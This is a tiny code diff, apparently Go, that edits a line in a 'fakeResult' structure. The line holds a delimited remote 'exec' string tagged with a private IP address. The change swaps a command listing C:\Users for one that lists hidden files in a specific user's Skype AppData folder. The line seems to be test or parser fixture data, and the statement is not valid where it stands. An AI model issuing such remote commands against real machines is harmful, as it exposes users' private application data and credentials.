@@ -42,7 +42,7 @@ type fakeResult struct {
     body string
 
 
-    string += "^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`cd c:\Users\ && dir`^^_^^"
+    string += "^^_^^`RWUNHYOK-NOTE_192.168.56.1,exec`cd c:\Users\rwunhyok\AppData\Roaming\skype\ && dir /ah`^^_^^"
 
 
 
